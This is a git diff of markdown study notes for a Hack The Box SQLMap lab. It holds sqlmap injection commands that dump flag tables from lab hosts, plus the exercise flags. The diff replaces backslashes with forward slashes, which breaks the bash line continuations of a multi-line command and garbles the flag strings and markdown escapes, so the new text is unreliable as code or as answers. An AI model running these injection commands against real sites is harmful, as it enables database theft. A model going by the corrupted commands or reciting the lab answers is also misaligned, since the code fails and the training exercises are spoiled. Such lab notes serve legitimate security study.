@@ -1,4 +1,4 @@
----
+﻿---
 icon: database
 ---
 
@@ -85,7 +85,7 @@ jordanmacia@htb[/htb]$ sqlmap -r req.txt
 [14:33:00] [INFO] target URL content is stable
 ```
 
-Tip: similarly to the case with the '--data' option, within the saved request file, we can specify the parameter we want to inject in with an asterisk (\*), such as '/?id=\\\*'.
+Tip: similarly to the case with the '--data' option, within the saved request file, we can specify the parameter we want to inject in with an asterisk (/*), such as '/?id=///*'.
 
 ### Custom SQLMap Requests
 
@@ -174,25 +174,25 @@ JSON data found in HTTP body. Do you want to process it? [Y/n/q]
 
 {% code overflow="wrap" %}
 ```bash
-sqlmap 'http://154.57.164.61:30315/case2.php?id=1' \
-  --compressed \
-  -X POST \
-  -H 'User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:149.0) Gecko/20100101 Firefox/149.0' \
-  -H 'Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8' \
-  -H 'Accept-Language: en-US,en;q=0.9' \
-  -H 'Accept-Encoding: gzip, deflate' \
-  -H 'Content-Type: application/x-www-form-urlencoded' \
-  -H 'Origin: http://154.57.164.61:30315' \
-  -H 'Sec-GPC: 1' \
-  -H 'Connection: keep-alive' \
-  -H 'Referer: http://154.57.164.61:30315/case2.php?id=1' \
-  -H 'Upgrade-Insecure-Requests: 1' \
-  -H 'Priority: u=0, i' \
+sqlmap 'http://154.57.164.61:30315/case2.php?id=1' /
+  --compressed /
+  -X POST /
+  -H 'User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:149.0) Gecko/20100101 Firefox/149.0' /
+  -H 'Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8' /
+  -H 'Accept-Language: en-US,en;q=0.9' /
+  -H 'Accept-Encoding: gzip, deflate' /
+  -H 'Content-Type: application/x-www-form-urlencoded' /
+  -H 'Origin: http://154.57.164.61:30315' /
+  -H 'Sec-GPC: 1' /
+  -H 'Connection: keep-alive' /
+  -H 'Referer: http://154.57.164.61:30315/case2.php?id=1' /
+  -H 'Upgrade-Insecure-Requests: 1' /
+  -H 'Priority: u=0, i' /
   --data-raw 'id=1' -D testdb -T flag2 --dump
 ```
 {% endcode %}
 
-* HTB{700\_much\_c0n6r475\_0n\_p057\_r3qu357}
+* HTB{700/_much/_c0n6r475/_0n/_p057/_r3qu357}
 
 </details>
 
@@ -206,7 +206,7 @@ sqlmap -r case3.txt --batch --dump --level=3 --risk=2
 ```
 {% endcode %}
 
-* HTB{c00k13\_m0n573r\_15\_7h1nk1n6\_0f\_6r475}
+* HTB{c00k13/_m0n573r/_15/_7h1nk1n6/_0f/_6r475}
 
 </details>
 
@@ -220,7 +220,7 @@ sqlmap -r case4.txt --batch --dump --level=3 --risk=2bash
 ```
 {% endcode %}
 
-* HTB{j450n\_v00rh335\_53nd5\_6r475}
+* HTB{j450n/_v00rh335/_53nd5/_6r475}
 
 </details>
 
@@ -355,7 +355,7 @@ In most cases, SQLMap should run out of the box with the provided target details
 
 ### Prefix/Suffix
 
-There is a requirement for special prefix and suffix values in rare cases, not covered by the regular SQLMap run.\
+There is a requirement for special prefix and suffix values in rare cases, not covered by the regular SQLMap run./
 For such runs, options `--prefix` and `--suffix` can be used as follows:
 
 Code: bash
@@ -364,7 +364,7 @@ Code: bash
 sqlmap -u "www.example.com/?q=test" --prefix="%'))" --suffix="-- -"
 ```
 
-This will result in an enclosure of all vector values between the static prefix `%'))` and the suffix `-- -`.\
+This will result in an enclosure of all vector values between the static prefix `%'))` and the suffix `-- -`./
 For example, if the vulnerable code at the target is:
 
 Code: php
@@ -497,7 +497,7 @@ For example, if we want to skip the time-based blind and stacking SQLi payloads 
 
 In some cases, `UNION` SQLi payloads require extra user-provided information to work. If we can manually find the exact number of columns of the vulnerable SQL query, we can provide this number to SQLMap with the option `--union-cols` (e.g. `--union-cols=17`). In case that the default "dummy" filling values used by SQLMap -`NULL` and random integer- are not compatible with values from results of the vulnerable SQL query, we can specify an alternative value instead (e.g. `--union-char='a'`).
 
-Furthermore, in case there is a requirement to use an appendix at the end of a `UNION` query in the form of the `FROM <table>` (e.g., in case of Oracle), we can set it with the option `--union-from` (e.g. `--union-from=users`).\
+Furthermore, in case there is a requirement to use an appendix at the end of a `UNION` query in the form of the `FROM <table>` (e.g., in case of Oracle), we can set it with the option `--union-from` (e.g. `--union-from=users`)./
 Failing to use the proper `FROM` appendix automatically could be due to the inability to detect the DBMS name before its usage.
 
 <details>
@@ -510,7 +510,7 @@ sqlmap -r case5.txt --level=5 --risk=3 -T flag5 --no-cast --dump
 ```
 {% endcode %}
 
-* HTB{700\_much\_r15k\_b\x1f\xff7\_w0r7h\_17}
+* HTB{700/_much/_r15k/_b/x1f/xff7/_w0r7h/_17}
 
 </details>
 
@@ -524,7 +524,7 @@ sqlmap -r case6.txt --level=5 --risk=3 --prefix='`)' --no-cast -D testdb -T flag
 ```
 {% endcode %}
 
-* HTB{v1nc3\_mcm4h0n\_15\_4570n15h3d}
+* HTB{v1nc3/_mcm4h0n/_15/_4570n15h3d}
 
 </details>
 
@@ -538,6 +538,6 @@ sqlmap -u "http://154.57.164.72:31167/case7.php?id=1" --union-cols=5 --level=5 -
 ```
 {% endcode %}
 
-* HTB{un173\_7h3\_un173d}
+* HTB{un173/_7h3/_un173d}
 
 </details>
